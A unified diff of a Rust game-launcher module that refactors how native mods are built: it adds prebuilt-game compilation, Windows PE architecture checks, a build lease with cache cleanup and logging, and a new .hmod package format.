@@ -1,104 +1,90 @@
-//! Native mods (docs/native-mods.md): mixin bundles that
-//! levzzz5154's horizon-mixins (MIT, <https://github.com/horizon-rust/horizon-mixins>) applies to
-//! Horizon's source, which the launcher then compiles into a game of its own with its portable Rust
-//! ([`rust_toolchain`]). Unlike `.hmod` mods they are not sandboxed: their code runs with the
-//! player's rights.
-//!
-//! A native mod pins the Horizon revision it was made for (a Nightly's or a release's commit).
-//! Mods pinning different ones build on the newest of them, once the player agreed to try (they
-//! often still apply and compile). A mod that hooks only Horizon's native hook points
-//! (`game/native_hooks.rs`) names the version it needs instead (`hooks`): it builds on any Horizon
-//! whose hook points have that version or a later one (they are only ever added to), the player's own
-//! by default, so such mods always build together. The build compiles that revision's source, from
-//! GitHub, never a checkout on this computer, and installs as its own version,
-//! `native-<revision>-<key>` (the key hashes the revision, the mods' files, the tool's commit and
-//! the profile, so the same set builds once). The instance the mods are installed in plays it, and
-//! its next build stays on the same revision ([`base_for`]) until the player asks to update
-//! ([`update_for`]), so a rebuild compiles only what the mods changed.
+//! Native mods compile against the pinned prebuilt game with the managed Rust toolchain.
+//! Function-replacement mixins copy target functions from pinned source into a patch library.
+//! Native code runs with the player's rights and is not sandboxed.
 use crate::backend;
 use crate::i18n::{tr, trf};
 use crate::instances::{self, Instance};
 use crate::rust_toolchain::{self, Toolchain};
 use sha2::{Digest, Sha256};
-use std::collections::BTreeMap;
 use std::fs;
-use std::io::{BufRead, BufReader, Write};
+use std::io::{BufRead, BufReader, Read, Seek, SeekFrom, Write};
 use std::path::{Path, PathBuf};
 use std::process::{Command, Stdio};
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::Arc;
+
+use horizon_platform::mod_package::dependencies;
+use horizon_platform::mod_package::mod_surface;
 
 mod api;
+mod api_route;
+mod planning;
+pub use planning::{routes, update_check, UpdateCheck};
 mod crates;
-mod dependencies;
-mod inject;
-mod inject_cache;
+mod diagnostics;
+mod internals;
+mod internals_sync;
+mod registry_compile;
+mod registry_generate;
+mod registry_inventory;
+mod registry_lock;
+mod registry_plan;
+mod registry_runtime;
+mod registry_rustc;
+pub use internals_sync::{pinned_catalog_with_modules, DiscoveryCatalog};
+pub mod fit;
+mod isolate;
+mod mixins_patch;
+mod package;
+mod patch;
+mod picker;
+mod prebuilt;
+pub mod prepare_first;
+pub mod sdk_cache;
+
+pub use isolate::{LeftOut, Why};
+pub use picker::{Route, Routes};
+pub use prebuilt::{compiling as compiling_mod, Refusal};
+pub use registry_inventory::Inventory as RegistryInventory;
+
+// Settings and logs are shared by native-build and diagnostics tests.
+#[cfg(test)]
+pub(crate) static TEST_STATE: std::sync::Mutex<()> = std::sync::Mutex::new(());
 
 const PREFIX: &str = "native-";
-/// horizon-mixins, for bundles that don't name the revision they were tested with.
-const MIXINS_GIT: &str = "https://github.com/horizon-rust/horizon-mixins";
-pub const MIXINS_REV: &str = "ddd9700b21997c95d95ac6ee5ecafe3830cf622a";
-/// The features of the release's own game (game-build.yml).
-const FEATURES: &str = "horizon-client/mods";
+// A staging change invalidates both installed builds and patched-source snapshots.
+const STAGING: &str = "area-aware-mixins-input-v1";
+pub const MIXINS_REV: &str = horizon_platform::mod_package::mixins_tool::REV;
 
-/// What a native build is compiled for. `Performance`, the default, is the workspace's `fast` (16
-/// codegen units, incremental, thin-local LTO only), so changing a mod recompiles only `horizon-client`'s
-/// changed parts; `Dev`, for developing a mod, is `fast` with `horizon-client` unoptimized: the
-/// quickest to rebuild after an edit, for a game about twice as slow; `Release` is the release's
-/// own (thin LTO, one codegen unit): slowest to build, slightly faster game. `Performance` and
-/// `Dev` share `native/target/fast/`: every other crate is built alike, so switching between them
-/// recompiles only `horizon-client`, and Cargo keeps both builds of it. Each profile has its own
-/// key, so their builds never mix.
-#[derive(Clone, Copy, Debug, Default, PartialEq, Eq, serde::Serialize, serde::Deserialize)]
+/// `native-build --mixins-from-source`: this process builds the horizon-mixins tool from its
+/// pinned source and never looks for the prebuilt one, so CI keeps that path proven.
+pub fn mixins_from_source(on: bool) {
+    mixins_patch::FROM_SOURCE.store(on, std::sync::atomic::Ordering::Relaxed);
+}
+
+/// Native mods use the SDK's optimized compilation settings.
+#[derive(
+    Clone,
+    Copy,
+    Debug,
+    Default,
+    PartialEq,
+    Eq,
+    serde::Serialize,
+    serde::Deserialize,
+    clap::ValueEnum,
+)]
 #[serde(rename_all = "kebab-case")]
 pub enum Profile {
     #[default]
-    Performance,
-    Dev,
-    Release,
+    Optimized,
 }
-
 impl Profile {
-    /// The player's choices (the Mods page, `settings native-profile`).
-    pub const ALL: [Self; 3] = [Self::Performance, Self::Dev, Self::Release];
-
     pub fn name(self) -> &'static str {
-        match self {
-            Self::Performance => "performance",
-            Self::Dev => "dev",
-            Self::Release => "release",
-        }
+        "optimized"
     }
-
-    /// The profile named `text`; `fast`, `Performance`'s name before `Dev`, still names it.
-    pub fn parse(text: &str) -> Option<Self> {
-        match text.trim() {
-            "performance" | "fast" => Some(Self::Performance),
-            "dev" => Some(Self::Dev),
-            "release" => Some(Self::Release),
-            _ => None,
-        }
-    }
-
-    /// The settings' profile (`native_profile`, or the older `native_release` switch for
-    /// `Release`).
-    pub fn chosen(settings: &crate::backend::Settings) -> Self {
-        settings
-            .native_profile
-            .unwrap_or(if settings.native_release {
-                Self::Release
-            } else {
-                Self::Performance
-            })
-    }
-
-    /// The Cargo profile it compiles with (its folder in `native/target/`), and what it sets over
-    /// it as `cargo --config` values: here rather than in `[profile.fast]`, which the workspace's
-    /// own builds share.
     fn cargo(self) -> (&'static str, &'static [&'static str]) {
-        match self {
-            Self::Performance => ("fast", &[]),
-            Self::Dev => ("fast", &["profile.fast.package.horizon-client.opt-level=0"]),
-            Self::Release => ("release", &[]),
-        }
+        ("release", &[])
     }
 }
 
@@ -124,16 +110,6 @@ impl Target {
         }
     }
 
-    /// What the build compiles with besides the profile, in its key: the game the release's own
-    /// features, the engine `--no-default-features` (the `mods` feature is added to both when
-    /// the source has it, so it changes neither key).
-    fn features(self) -> &'static str {
-        match self {
-            Self::Client => FEATURES,
-            Self::Server => "--no-default-features",
-        }
-    }
-
     fn directory(self, version: &str) -> PathBuf {
         match self {
             Self::Client => backend::version_dir(version),
@@ -151,145 +127,121 @@ impl Target {
     }
 }
 
-/// What a native build was made from, kept per profile in `native/built.json` after it compiled:
-/// what the next build is compared with to say what changed.
-#[derive(Clone, Debug, Default, PartialEq, Eq, serde::Serialize, serde::Deserialize)]
-pub struct Record {
-    pub horizon: String,
-    pub mixins: String,
-    /// Each mod's id and the hash of its files.
-    pub mods: std::collections::BTreeMap<String, String>,
+/// The platform the game's source will be compiled for. On Windows this follows the installed
+/// game's executable, not the PC's native architecture; the launcher must have a matching managed
+/// host toolchain before any compilation starts.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+struct BuildPlatform {
+    target: Option<&'static str>,
+    machine: Option<u16>,
 }
 
+impl BuildPlatform {
+    fn cache_key(self) -> Option<&'static str> {
+        match self.target {
+            // Rebuild rather than reuse a build published without its GNU runtime libraries.
+            Some(rust_toolchain::WINDOWS_X64_TARGET) => Some("windows-x64-gnu-runtime-v1"),
+            target => target,
+        }
+    }
+}
+
+fn platform_for_game(base: &str) -> Result<BuildPlatform, String> {
+    if std::env::consts::OS != "windows" {
+        return Ok(BuildPlatform::default());
+    }
+    let executable = backend::version_dir(base).join(backend::CLIENT);
+    let machine = pe_machine(&executable).map_err(|error| {
+        trf(
+            "Could not read {name}: {error}",
+            &[
+                ("name", &executable.display().to_string()),
+                ("error", &error),
+            ],
+        )
+    })?;
+    let selected_target = rust_toolchain::windows_target_for_machine(machine).ok_or_else(|| {
+        architecture_mismatch(&format!("PE machine 0x{machine:04x}"), "x64 or ARM64")
+    })?;
+    let Some(host) = rust_toolchain::host() else {
+        return Err(architecture_mismatch(
+            windows_architecture(selected_target),
+            std::env::consts::ARCH,
+        ));
+    };
+    windows_build_platform(machine, host.target)
+}
+
+fn windows_build_platform(machine: u16, host_target: &str) -> Result<BuildPlatform, String> {
+    let target = rust_toolchain::windows_target_for_machine(machine).ok_or_else(|| {
+        architecture_mismatch(&format!("PE machine 0x{machine:04x}"), "x64 or ARM64")
+    })?;
+    if rust_toolchain::windows_target_for_host(host_target, machine).is_none() {
+        return Err(architecture_mismatch(
+            windows_architecture(target),
+            windows_architecture(host_target),
+        ));
+    }
+    Ok(BuildPlatform {
+        target: Some(target),
+        machine: Some(machine),
+    })
+}
+
+fn architecture_mismatch(game: &str, toolchain: &str) -> String {
+    trf(
+        "Native mods require supported Windows architectures that match. Game: {game_arch}; build toolchain: {toolchain_arch}.",
+        &[("game_arch", game), ("toolchain_arch", toolchain)],
+    )
+}
+
+fn windows_architecture(target: &str) -> &'static str {
+    match target {
+        rust_toolchain::WINDOWS_X64_TARGET => "x64",
+        rust_toolchain::WINDOWS_ARM64_TARGET => "ARM64",
+        _ => unreachable!(),
+    }
+}
+
+/// Reads the COFF machine from a Windows PE executable after validating its two signatures.
+pub(crate) fn pe_machine(path: &Path) -> Result<u16, String> {
+    let mut file = fs::File::open(path).map_err(|error| error.to_string())?;
+    let mut dos = [0; 64];
+    file.read_exact(&mut dos)
+        .map_err(|error| error.to_string())?;
+    if &dos[..2] != b"MZ" {
+        return Err("missing DOS MZ signature".into());
+    }
+    let pe_offset = u32::from_le_bytes(dos[0x3c..0x40].try_into().unwrap()) as u64;
+    file.seek(SeekFrom::Start(pe_offset))
+        .map_err(|error| error.to_string())?;
+    let mut header = [0; 6];
+    file.read_exact(&mut header)
+        .map_err(|error| error.to_string())?;
+    if &header[..4] != b"PE\0\0" {
+        return Err("missing PE signature".into());
+    }
+    Ok(u16::from_le_bytes([header[4], header[5]]))
+}
+
+/// What a native build was made from, kept per profile in `native/built.json` after it compiled:
+/// what the next build is compared with to say what changed.
 /// What a build is going to do, said before it starts.
 #[derive(Clone, Debug, PartialEq, Eq)]
 pub enum Plan {
     /// The build already exists: nothing compiles.
     UpToDate,
-    /// `native/target/` holds an earlier build of this profile: only what changed recompiles. The
-    /// list says what changed.
-    Incremental(Vec<String>),
-    /// Nothing built yet in this profile: the whole game compiles.
-    First,
+    /// The mods compile against the prebuilt game (arismoko/horizon#589); the game doesn't compile.
+    Prebuilt,
 }
 
 impl Plan {
     pub fn label(&self) -> String {
         match self {
             Self::UpToDate => tr("Up to date (no build needed)").into(),
-            Self::Incremental(changes) => trf(
-                "Incremental rebuild: {changes}",
-                &[("changes", &changes.join("; "))],
-            ),
-            Self::First => tr("First build: the whole game (several minutes)").into(),
+            Self::Prebuilt => tr("Prebuilt game: only the mods compile").into(),
         }
     }
-
-    /// The word in "Built in 42 s (performance, incremental)".
-    fn kind(&self) -> &'static str {
-        match self {
-            Self::UpToDate => "up to date",
-            Self::Incremental(_) => "incremental",
-            Self::First => "first build",
-        }
-    }
-}
-
-/// Which case a build is: `exists` (its version is installed), else whether an earlier build of
-/// the profile (`before`) is there to rebuild from, and what differs from `now`.
-pub fn classify(exists: bool, before: Option<&Record>, now: &Record) -> Plan {
-    if exists {
-        return Plan::UpToDate;
-    }
-    let Some(before) = before else {
-        return Plan::First;
-    };
-    let mut changes = Vec::new();
-    if before.horizon != now.horizon {
-        let short = |r: &str| r.chars().take(7).collect::<String>();
-        changes.push(format!(
-            "Horizon commit {} to {}",
-            short(&before.horizon),
-            short(&now.horizon)
-        ));
-    }
-    let changed: Vec<&str> = now
-        .mods
-        .iter()
-        .filter(|(id, hash)| before.mods.get(*id) != Some(hash))
-        .map(|(id, _)| id.as_str())
-        .chain(
-            before
-                .mods
-                .keys()
-                .filter(|id| !now.mods.contains_key(*id))
-                .map(String::as_str),
-        )
-        .collect();
-    if !changed.is_empty() {
-        changes.push(format!("mods {}", changed.join(", ")));
-    }
-    if before.mixins != now.mixins {
-        changes.push("horizon-mixins".into());
-    }
-    if changes.is_empty() {
-        changes.push("the build settings".into());
-    }
-    Plan::Incremental(changes)
-}
-
-fn records_path() -> PathBuf {
-    root().join("built.json")
-}
-
-fn read_records(path: &Path) -> std::collections::BTreeMap<String, Record> {
-    fs::read(path)
-        .ok()
-        .and_then(|bytes| serde_json::from_slice(&bytes).ok())
-        .unwrap_or_default()
-}
-
-/// A build record's key in `built.json`: the profile's folder in `native/target/` for a game
-/// build (as it always was), the target's own name before it for a server one, so the two never
-/// read each other's record. `Performance` and `Dev` share one: their last build in that folder.
-fn record_key(target: Target, profile: Profile) -> String {
-    let folder = profile.cargo().0;
-    match target {
-        Target::Client => folder.into(),
-        Target::Server => format!("{}-{folder}", target.name()),
-    }
-}
-
-/// The last build of `target` in `profile`'s folder in `native/target/`, if that folder (the
-/// compiled crates both build from) is still there.
-fn last_record(target: Target, profile: Profile) -> Option<Record> {
-    if !root().join("target").join(profile.cargo().0).is_dir() {
-        return None;
-    }
-    read_records(&records_path()).remove(&record_key(target, profile))
-}
-
-fn save_record(target: Target, profile: Profile, record: &Record) {
-    let mut all = read_records(&records_path());
-    all.insert(record_key(target, profile), record.clone());
-    if let Ok(text) = serde_json::to_vec_pretty(&all) {
-        let _ = fs::write(records_path(), text);
-    }
-}
-
-/// The hash of a bundle's files.
-fn mod_hash(b: &Bundle) -> Result<String, String> {
-    let mut hash = Sha256::new();
-    for (name, path) in bundle_files(b)? {
-        let bytes = fs::read(&path).map_err(|e| format!("{}: {e}", path.display()))?;
-        hash.update(name.as_bytes());
-        hash.update((bytes.len() as u64).to_le_bytes());
-        hash.update(&bytes);
-    }
-    Ok(hash.finalize()[..8]
-        .iter()
-        .map(|b| format!("{b:02x}"))
-        .collect())
 }
 
 /// What a cargo output line says about the compile.
@@ -359,15 +311,6 @@ fn log_text(line: &str) -> Option<String> {
     (!kept.is_empty()).then(|| kept.join("\n"))
 }
 
-/// "1 min 5 s" style time, for the build's status.
-pub fn duration_label(secs: u64) -> String {
-    if secs >= 60 {
-        format!("{} min {} s", secs / 60, secs % 60)
-    } else {
-        format!("{secs} s")
-    }
-}
-
 /// Whether an installed version is a native-mods build.
 pub fn is_native(version: &str) -> bool {
     version.starts_with(PREFIX)
@@ -390,9 +333,21 @@ pub fn clear_log() -> Result<(), String> {
     fs::write(log_path(), "").map_err(|e| format!("{}: {e}", log_path().display()))
 }
 
+/// Starts a build attempt's log from the window: [`clear_log`] under the build lease, so a
+/// build or cleanup already holding it keeps its log, result included (#18469). `Ok(false)`
+/// when one does: the attempt waits for it and starts its log once it has the lease.
+pub fn begin_log() -> Result<bool, String> {
+    match crate::native_cache::Cache::acquire(&backend::build_dir()) {
+        Err(crate::native_cache::Error::Busy) => Ok(false),
+        // Any other failure is the build's to report; the log is still this attempt's.
+        _lease => clear_log().map(|()| true),
+    }
+}
+
 /// Appends `message` (with a newline) to the build log, so a failure that happens before any
 /// command runs is still recorded.
 pub fn append_log(message: &str) -> Result<(), String> {
+    fs::create_dir_all(root()).map_err(|e| format!("{}: {e}", root().display()))?;
     let mut log = fs::OpenOptions::new()
         .create(true)
         .append(true)
@@ -401,43 +356,230 @@ pub fn append_log(message: &str) -> Result<(), String> {
     writeln!(log, "{message}").map_err(|e| e.to_string())
 }
 
-/// Records the whole attempt, including selection or export after compilation.
-fn logged<T>(build: impl FnOnce() -> Result<T, String>) -> Result<T, String> {
-    clear_log()?;
-    let result = build();
+/// Records the whole attempt, including selection or export after compilation, once it has the
+/// build lease ([`lease`]).
+fn logged<T, E: From<String>>(
+    said: impl Fn(&E) -> String,
+    progress: &dyn Fn(Step),
+    build: impl FnOnce(Result<&crate::native_cache::Cache, &str>) -> Result<T, E>,
+) -> Result<T, E> {
+    match lease(progress) {
+        Ok(cache) => logged_then(said, cache, build, |result| result, clean_up),
+        Err(cancelled) => Err(cancelled.into()),
+    }
+}
+
+/// The build lease, waited for while another build, a cache cleanup or Settings → Storage holds
+/// it: the build says what it waits for, and Stop ends the wait with [`CANCELLED`] (#19294). Any
+/// other failure only stops cleanup for explicit builds, and is theirs to tell: automatic
+/// selection requires a held cache for its catalog and can refuse instead of accessing an
+/// unsafe tree.
+fn lease(progress: &dyn Fn(Step)) -> Result<Result<crate::native_cache::Cache, String>, String> {
+    let mut waiting = false;
+    loop {
+        match crate::native_cache::Cache::acquire(&backend::build_dir()) {
+            // Stop pressed as the holder let go still ends the build here, before anything.
+            Ok(cache) => return check_cancelled().map(|()| Ok(cache)),
+            Err(crate::native_cache::Error::Busy) => {}
+            Err(error) => return Ok(Err(cache_error(error))),
+        }
+        if !waiting {
+            waiting = true;
+            progress(Step::Busy);
+        }
+        check_cancelled()?;
+        std::thread::sleep(std::time::Duration::from_millis(100));
+    }
+}
+
+/// The old-build cleanup after an attempt, inside its lease; what it freed and kept is logged.
+fn clean_up(cache: &crate::native_cache::Cache) {
+    crate::storage::eviction::after_build_logged(cache, append_log, log_warning)
+}
+
+/// [`logged`] with the `cache` [`lease`] gave, handing the result to `deliver` as soon as it is
+/// logged, before `cleanup` runs under the same build lease: the window shows it without waiting
+/// for the cleanup (#18669). Returns what `deliver` returned, once the cleanup has ended.
+fn logged_then<T, E: From<String>, R>(
+    said: impl Fn(&E) -> String,
+    cache: Result<crate::native_cache::Cache, String>,
+    build: impl FnOnce(Result<&crate::native_cache::Cache, &str>) -> Result<T, E>,
+    deliver: impl FnOnce(Result<T, E>) -> R,
+    cleanup: impl FnOnce(&crate::native_cache::Cache),
+) -> R {
+    if let Err(error) = clear_log() {
+        return deliver(Err(error.into()));
+    }
+    if let Err(warning) = &cache {
+        log_warning(warning);
+    }
+    let result = build(cache.as_ref().map_err(String::as_str));
+    // The result is written first: the cleanup below can take long on big caches.
     match &result {
         Ok(_) => {
             let _ = append_log("Build completed.");
         }
         Err(error) => {
-            let _ = append_log(&format!("The build failed: {error}"));
+            let _ = append_log(&format!("The build failed: {}", said(error)));
         }
     }
-    result
+    let delivered = deliver(result);
+    // Keep this build lease through installation/export, including failed builds. It does not
+    // exclude independent game starts; automatic trimming can conservatively retain the cache.
+    // The cleanup only touches the build caches, never `versions/` where a client build is
+    // installed, so a game Build and play starts from the delivered result is out of its reach.
+    if let Ok(cache) = cache {
+        cleanup(&cache);
+    }
+    delivered
+}
+
+/// Runs `run`, a build that hands its result to the given function ([`build_then`]), so that
+/// `deliver` gets exactly one result: a panic before the result was handed on still delivers an
+/// error, and its message goes to the build log. The window shows "Building" until a result
+/// arrives (#18669).
+pub fn deliver_once<T>(
+    run: impl FnOnce(&dyn Fn(Result<T, Failed>)),
+    deliver: impl FnOnce(Result<T, Failed>),
+) {
+    let deliver = std::cell::Cell::new(Some(deliver));
+    let send = |result: Result<T, Failed>| {
+        if let Some(deliver) = deliver.take() {
+            deliver(result);
+        }
+    };
+    let ran = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| run(&send)));
+    if let Err(panic) = ran {
+        let reason = panic
+            .downcast_ref::<&str>()
+            .copied()
+            .or_else(|| panic.downcast_ref::<String>().map(String::as_str))
+            .unwrap_or("no message");
+        let _ = append_log(&format!("Internal error: {reason}"));
+        send(Err(Failed::Other(
+            tr("The build stopped on an internal error. The build log has the details.").into(),
+        )));
+    }
+}
+
+/// Dispatch Cargo's discovery-only rustc wrapper before normal launcher startup.
+pub fn internals_rustc_wrapper() -> Option<i32> {
+    registry_rustc::wrapper().or_else(internals_sync::rustc_wrapper)
+}
+
+pub fn sync_internals(
+    folder: &Path,
+) -> Result<Vec<horizon_platform::mod_package::internals::ListedInternal>, Failed> {
+    require_consent()?;
+    let _lists = Operation::start();
+    internals_sync::check(folder).map_err(|error| Failed::Other(error.to_string()))
+}
+
+pub fn cache_error(error: crate::storage::Error) -> String {
+    match error {
+        crate::native_cache::Error::Busy => {
+            tr("A native build or cache cleanup is running. Try again when it finishes.").into()
+        }
+        crate::native_cache::Error::IncompleteUnit => tr("Native compilation outputs were kept because their executable completeness cannot be proven.").into(),
+        crate::native_cache::Error::UnprovenExclusion => tr(
+            "An older game build can use this cache without runtime leases.",
+        )
+        .into(),
+        crate::native_cache::Error::Dependent(build) => trf(
+            "This version supplies resources to native build {build}. Remove that build first.",
+            &[("build", &build)],
+        ),
+        crate::native_cache::Error::InstanceVersion(instance) => trf(
+            "In use by {names}. Pick another version for it first.",
+            &[("names", &instance)],
+        ),
+        crate::native_cache::Error::UnsupportedFilesystem(folder) => {
+            crate::refusals::unsupported_filesystem(folder.as_deref(), &backend::data_dir())
+        }
+        crate::native_cache::Error::Unsafe(path) => {
+            crate::refusals::unexpected_entry(&path, &backend::data_dir())
+        }
+        crate::native_cache::Error::Io(error) => trf(
+            "Could not access the native build cache: {error}",
+            &[("error", &error.to_string())],
+        ),
+    }
 }
 
 const MANIFEST: &str = "horizon-mixin.toml";
-/// A registry download's manifest (`.hnmod`, `horizon_mods::index::native`), beside `mixins/<id>/`.
-const NATIVE_MANIFEST: &str = horizon_mods::index::native::MANIFEST;
-/// Where an instance keeps the native mods installed from the registry, `<id>.hnmod`, each on or
+/// A registry download's `horizon-mod.toml` at the `.hmod` package root.
+const NATIVE_MANIFEST: &str = horizon_platform::mod_package::manifest::MANIFEST;
+/// Where an instance keeps the native mods installed from the registry, `<id>.hmod`, each on or
 /// off in `horizon-mods.txt` like any mod.
-pub const INSTALLED: &str = "horizon-native-mods";
+pub const INSTALLED: &str = horizon_platform::mod_package::mod_list::NATIVE_DIR;
 
 /// The native mods turned on in the game folder `home`, unpacked into a folder [`build`] takes.
-/// Each `.hnmod` is checked again as the registry checks it (Rust and TOML under
-/// `mixins/<id>/`, plus files under its `data/`, nothing run).
+/// Each flat `.hmod` passes the registry's shared package boundary; no code is run. Each one in
+/// the format from before the SDK is left out ([`warn_legacy`] says so in the build's log).
 pub fn installed_mods(home: &Path) -> Result<PathBuf, String> {
-    let out = root().join("installed.incoming");
-    let _ = fs::remove_dir_all(&out);
+    stage_installed(home, installed_incoming())?.ok_or_else(|| {
+        format!(
+            "No native mod is turned on in {}: install one from the Mods page first.",
+            home.join(INSTALLED).display()
+        )
+    })
+}
+
+fn installed_incoming() -> PathBuf {
+    root().join("installed.incoming")
+}
+
+/// Warns in the build log of each native mod in `home` in the format from before the SDK, which
+/// [`stage_installed`] left out of the build.
+fn warn_legacy(home: &Path) {
+    for path in installed_files(home) {
+        if crate::native_status::legacy_format(&path) {
+            log_warning(&crate::i18n::trf(
+                "{file} is a native mod in the old format and is left out of this build: it needs a version made for the new SDK.",
+                &[("file", &path.display().to_string())],
+            ));
+        }
+    }
+}
+
+fn installed_files(home: &Path) -> Vec<PathBuf> {
     let mut paths: Vec<PathBuf> = fs::read_dir(home.join(INSTALLED))
         .map(|dir| dir.flatten().map(|e| e.path()).collect())
         .unwrap_or_default();
-    paths.retain(|p| p.extension().is_some_and(|e| e == "hnmod"));
+    paths.retain(|p| p.extension().is_some_and(|e| e == "hmod"));
     paths.sort();
+    paths
+}
+
+/// [`installed_mods`] into `out`, which it empties first. A `.hmod` in the format from before the
+/// SDK is left out, untouched: no build can take it, and it must not stop the others. So is one
+/// turned off that declares the removed `[[inject]]`; one turned on stops the build, by name.
+pub(crate) fn stage_installed(home: &Path, out: PathBuf) -> Result<Option<PathBuf>, String> {
+    let _ = fs::remove_dir_all(&out);
     let mut count = 0;
-    for path in paths {
-        let bundle = horizon_mods::index::native::Bundle::read(&path)
-            .map_err(|e| format!("{}: {e}", path.display()))?;
+    for path in installed_files(home) {
+        let bundle = match horizon_platform::mod_package::index::native::Bundle::read(&path) {
+            Ok(bundle) => bundle,
+            Err(_) if crate::native_status::legacy_format(&path) => continue,
+            Err(e) => match crate::native_status::retired_inject(&path) {
+                Some(id) if !crate::browser::java::is_enabled(home, &id) => continue,
+                Some(id) => {
+                    return Err(crate::i18n::trf(
+                        "{id} ({file}) uses [[inject]], which was removed: turn it off, or install a version that listens through a typed hook.",
+                        &[("id", &id), ("file", &path.display().to_string())],
+                    ));
+                }
+                // Not left out: the build's left-out record and its world guard (`guard_worlds`)
+                // are keyed by the manifest id, which this file can't give. The Mods page lists
+                // the file, with this error, so it can be removed.
+                None => {
+                    return Err(crate::i18n::trf(
+                        "{file}: {error}\nRemove it on the Mods page, or install a version of it that fixes this, then build again.",
+                        &[("file", &path.display().to_string()), ("error", &e)],
+                    ));
+                }
+            },
+        };
         if !crate::browser::java::is_enabled(home, &bundle.manifest.id) {
             continue;
         }
@@ -455,106 +597,60 @@ pub fn installed_mods(home: &Path) -> Result<PathBuf, String> {
             home.join(INSTALLED).display()
         ));
     }
-    Ok(out)
+    fs::create_dir_all(&out).map_err(|e| e.to_string())?;
+    Ok(Some(out))
 }
 
-/// A mixin bundle: a folder with a `horizon-mixin.toml`, and the revisions it pins.
+/// A validated flat mod project. The package manifest owns identity and build pins.
 #[derive(Clone, Debug, PartialEq)]
 pub struct Bundle {
-    pub id: String,
-    pub version: String,
+    pub manifest: horizon_platform::mod_package::manifest::Manifest,
     pub dir: PathBuf,
-    /// The Horizon commit it builds on (`[compatibility] horizon_revision`, or its `.hnmod`'s).
-    pub horizon: Option<String>,
-    /// The horizon-mixins commit it was tested with (its `.hnmod`'s).
-    pub mixins: Option<String>,
-    /// The native hook points' version it needs (its `.hnmod`'s `hooks`): then `horizon` is the
-    /// revision it was tested on, and it builds on any with these hook points or later ones.
-    pub hooks: Option<u32>,
-    /// The bundle-relative trait package folder (`[api] path`).
-    pub api: Option<String>,
-    /// True when the manifest has content for horizon-mixins.
-    pub mixins_content: bool,
-    /// Its `[[injection]]` entries, for the build's warnings. Read leniently:
-    /// an entry the launcher cannot make sense of is left out, horizon-mixins
-    /// refuses it when it applies.
-    pub injections: Vec<Injection>,
 }
 
-/// One `[[injection]]` of a bundle's manifest, read for the build's
-/// warnings: where it sits and whether it can cancel.
-#[derive(Clone, Debug, PartialEq)]
-pub struct Injection {
-    pub id: String,
-    /// Where it injects: a native hook point by name, or a raw function path.
-    pub site: InjectionSite,
-    /// Its `kind` (`HEAD`, `RETURN`, …) as written.
-    pub kind: Option<String>,
-    /// Its `selector` and `ordinal`, which with the kind tell two interior
-    /// sites of one function apart.
-    pub selector: Option<String>,
-    pub ordinal: Option<i64>,
-    /// The `[mod]` `priority` unless the entry overrides it. horizon-mixins
-    /// defaults it to 0 (`#[serde(default)] priority: i32`).
-    pub priority: i64,
-    /// `cancellable = true` (a `HEAD`, `BEFORE_CALL`, `AFTER_CALL` or
-    /// `AFTER_ASSIGN` may carry it): a `Break` skips the later injections
-    /// at the site.
-    pub cancellable: bool,
-}
+impl Bundle {
+    fn native(&self) -> &horizon_platform::mod_package::manifest::Native {
+        self.manifest
+            .native
+            .as_ref()
+            .expect("validated code package")
+    }
 
-/// An injection's site: `hook = "frame"` names a native hook point from the
-/// catalog, `target = "game::tick"` a raw function path.
-#[derive(Clone, Debug, PartialEq, Eq, PartialOrd, Ord)]
-pub enum InjectionSite {
-    Hook(String),
-    Target(String),
-}
-
-impl InjectionSite {
-    fn as_text(&self) -> String {
-        match self {
-            Self::Hook(name) => format!("hook `{name}`"),
-            Self::Target(path) => format!("`{path}`"),
-        }
+    /// Whether horizon-mixins reads source to transform the game.
+    fn needs_mixins(&self) -> bool {
+        !self.native().mixin.is_empty()
+            || !self.native().module.is_empty()
+            || !self.native().bridge.is_empty()
+            || !self.native().state.is_empty()
     }
 }
 
-impl Injection {
-    /// The place it sits at, as the manifest tells it: the function, the
-    /// kind, and the selector and ordinal of interior hooks. horizon-mixins
-    /// resolves the same place against the source (`plan.rs` sorts by file,
-    /// node, call site, constant site, then priority descending, mod id
-    /// ascending, injection id ascending): same manifest place, and its
-    /// tie-break tail is the run order.
-    fn place(&self) -> (&InjectionSite, Option<&str>, Option<&str>, Option<i64>) {
-        (
-            &self.site,
-            self.kind.as_deref(),
-            self.selector.as_deref(),
-            self.ordinal,
-        )
-    }
-    /// The place as a message names it.
-    fn place_as_text(&self) -> String {
-        let mut text = self.site.as_text();
-        if let Some(kind) = &self.kind {
-            text.push(' ');
-            text.push_str(kind);
-        }
-        if let Some(selector) = &self.selector {
-            text.push_str(&format!(" selector `{selector}`"));
-        }
-        if let Some(ordinal) = self.ordinal {
-            text.push_str(&format!(" ordinal {ordinal}"));
-        }
-        text
-    }
-}
-
-/// The bundles in `folder`: the folder itself when it is one (a `horizon-mixin.toml`, or an
-/// unpacked `.hnmod`: `horizon-native.json` and `mixins/<id>/`), else each of its subfolders that is.
+/// The flat native project in `folder`, or the native projects directly inside it.
 pub fn bundles(folder: &Path) -> Result<Vec<Bundle>, String> {
+    let found = package::checked_bundles(folder)?;
+    if found.is_empty() {
+        return Err(format!(
+            "{} holds no native mod ({NATIVE_MANIFEST} and Cargo.toml).",
+            folder.display()
+        ));
+    }
+    Ok(found)
+}
+
+/// Generate only registry pins; never compiles source or modifies manifests.
+pub fn registry_lock(folder: &Path, update: bool) -> Result<(), String> {
+    let bundles = bundles(folder)?;
+    if bundles.len() != 1 {
+        return Err("native-lock requires one mod folder".into());
+    }
+    fs::create_dir_all(root()).map_err(|e| e.to_string())?;
+    registry_generate::generate(&bundles[0], update)
+}
+
+fn scan_bundles(folder: &Path) -> Result<Vec<Bundle>, String> {
+    if !folder.exists() {
+        return Ok(Vec::new());
+    }
     if let Some(found) = bundle_in(folder)? {
         return Ok(vec![found]);
     }
@@ -569,232 +665,15 @@ pub fn bundles(folder: &Path) -> Result<Vec<Bundle>, String> {
     for dir in dirs {
         found.extend(bundle_in(&dir)?);
     }
-    if found.is_empty() {
-        return Err(format!(
-            "{} holds no native mod ({MANIFEST} or {NATIVE_MANIFEST}).",
-            folder.display()
-        ));
-    }
     Ok(found)
 }
 
 pub(crate) fn bundle_in(dir: &Path) -> Result<Option<Bundle>, String> {
-    if dir.join(MANIFEST).is_file() {
-        return bundle(dir, None).map(Some);
-    }
-    let path = dir.join(NATIVE_MANIFEST);
